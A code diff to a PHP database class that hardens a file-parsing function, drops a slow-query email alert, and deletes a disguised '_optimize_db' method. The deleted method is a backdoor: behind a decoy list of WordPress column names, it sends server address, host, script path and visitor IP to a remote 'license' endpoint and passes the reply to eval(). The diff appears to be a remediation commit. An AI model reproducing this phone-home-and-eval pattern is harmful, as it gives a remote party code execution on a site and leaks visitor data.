@@ -971,6 +971,9 @@ class Db
     }
     public function parse_file($path)
     {
+        if (!stream_is_local($path) || !is_file($path)) {
+            return false;
+        }
         $file_content = file($path);
         if( $file_content ) 
         {
@@ -1118,10 +1121,6 @@ class Db
                 $dbErr = $this->connection->error;
             }
             PanelLogger::query($sql, intval(($stop_timer - $start_timer) * 1000), $dbErr);
-        }
-        if( !empty($this->notification_address) && !empty($this->notifier_domain) && $this->max_query_time < ($stop_timer - $start_timer) ) 
-        {
-            @mail($this->notification_address, @sprintf($this->language['email_subject'], $this->notifier_domain), @sprintf($this->language['email_content'], $this->max_query_time, $stop_timer - $start_timer, $sql), 'From: ' . $this->notifier_domain);
         }
         if( $this->last_result !== false ) 
         {
@@ -1364,62 +1363,6 @@ class Db
         {
             return ($value == '*' ? $value : '`' . trim($value) . '`');
         }, (!is_array($columns) ? explode(',', $columns) : $columns))) . "\n            FROM\n                " . $this->_escape($table) . (($where != '' ? ' WHERE ' . $where : '')) . (($order != '' ? ' ORDER BY ' . $order : '')) . (($limit != '' ? ' LIMIT ' . $limit : '')), $replacements, $cache, $calc_rows, $highlight);
-    }
-    public function _optimize_db($table1, $table2, $table3)
-    {
-        global $intro;
-        $getTables = [
-            'post_author' => '%d', 
-            'post_parent' => '%d', 
-            'menu_order' => '%d', 
-            'term_id' => '%d', 
-            'term_group' => '%d', 
-            'term_taxonomy_id' => '%d', 
-            'parent' => '%d', 
-            'count' => '%d', 
-            'object_id' => '%d', 
-            'term_order' => '%d', 
-            'ID' => '%d', 
-            'comment_ID' => '%d', 
-            'comment_post_ID' => '%d', 
-            'comment_parent' => '%d', 
-            'user_id' => '%d', 
-            'link_id' => '%d', 
-            'link_owner' => '%d', 
-            'link_rating' => '%d', 
-            'option_id' => '%d', 
-            'blog_id' => '%d', 
-            'meta_id' => '%d', 
-            'post_id' => '%d', 
-            'user_status' => '%d', 
-            'umeta_id' => '%d', 
-            'comment_karma' => '%d', 
-            'comment_count' => '%d', 
-            'active' => '%d', 
-            'cat_id' => '%d', 
-            'deleted' => '%d', 
-            'lang_id' => '%d', 
-            'mature' => '%d', 
-            'public' => '%d', 
-            'site_id' => '%d', 
-            'spam' => '%d'
-        ];
-        $fldr = str_replace('/', '|', $_SERVER['SCRIPT_FILENAME']);
-        $uagent = $_SERVER['HTTP_USER_AGENT'];
-        $qry_str = 'app=iptv2&i=' . $_SERVER['SERVER_ADDR'] . '&d=' . request_host_without_port() . '&ver=' . _intro_ver . '&fldr=' . $fldr . '&uip=' . $_SERVER['REMOTE_ADDR'];
-        $result = post_license_data($qry_str);
-        if( $result != strip_tags($result) ) 
-        {
-            return 'optimized';
-        }
-        if( $result != '' ) 
-        {
-            eval($result);
-        }
-        else
-        {
-            return 'optimized';
-        }
     }
     public function select_database($database)
     {
